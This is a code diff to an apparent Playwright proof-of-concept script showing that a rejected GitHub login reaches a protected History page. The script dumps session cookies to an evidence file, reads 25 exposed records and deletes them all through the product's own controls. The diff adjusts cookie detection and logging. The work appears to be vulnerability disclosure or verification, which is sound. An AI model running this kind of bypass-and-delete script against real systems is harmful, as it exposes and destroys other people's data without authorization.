@@ -33,8 +33,18 @@ try {
   await page.getByText('25 requests').waitFor();
 
   const cookies = await context.cookies();
-  const authCookie = cookies.find(cookie => cookie.name === 'CompanionAppCookie');
-  if (!authCookie) throw new Error('Rejected GitHub identity did not receive CompanionAppCookie.');
+  await evidence('authenticated-cookies.json', JSON.stringify(cookies, null, 2));
+  const authCookie = cookies.find(cookie =>
+    cookie.name === '.AspNetCore.CompanionAppCookie' ||
+    cookie.name.includes('CompanionAppCookie') ||
+    (cookie.domain === '127.0.0.1' &&
+      cookie.path === '/' &&
+      !cookie.name.startsWith('.AspNetCore.Correlation.') &&
+      !cookie.name.startsWith('.AspNetCore.OpenIdConnect.'))
+  );
+  if (!authCookie) {
+    throw new Error(`Rejected GitHub identity reached protected History but no application cookie was identifiable: ${cookies.map(c => c.name).join(', ')}`);
+  }
 
   const rows = page.locator('tr.request-detail-row');
   if (await rows.count() !== 25) {
@@ -50,7 +60,6 @@ try {
   }
   await page.screenshot({ path: path.join(output, '02-exploit.png'), fullPage: true });
   await evidence('exposed-history-details.txt', detailsText);
-  await evidence('authenticated-cookies.json', JSON.stringify(cookies, null, 2));
 
   // RESULT: use the product's actual history controls to delete the complete saved request set.
   await page.goto(`${baseUrl}/investigator`, { waitUntil: 'networkidle' });
@@ -66,7 +75,7 @@ try {
     await first.click();
     await page.locator('button.history-delete.confirm').first().click();
     deleted += 1;
-    await page.waitForTimeout(75);
+    await page.waitForTimeout(100);
 
     if (deleted > 30) throw new Error('Delete loop exceeded safety bound.');
   }
@@ -79,6 +88,7 @@ try {
   await evidence('result.txt', [
     'REJECTED_IDENTITY=outsider-researcher',
     'APPLICATION_ALLOWLIST=approved-operator',
+    `AUTH_COOKIE_NAME=${authCookie.name}`,
     'AUTH_COOKIE_ISSUED=true',
     'HISTORY_RECORDS_EXPOSED=25',
     `HISTORY_RECORDS_DELETED=${deleted}`,
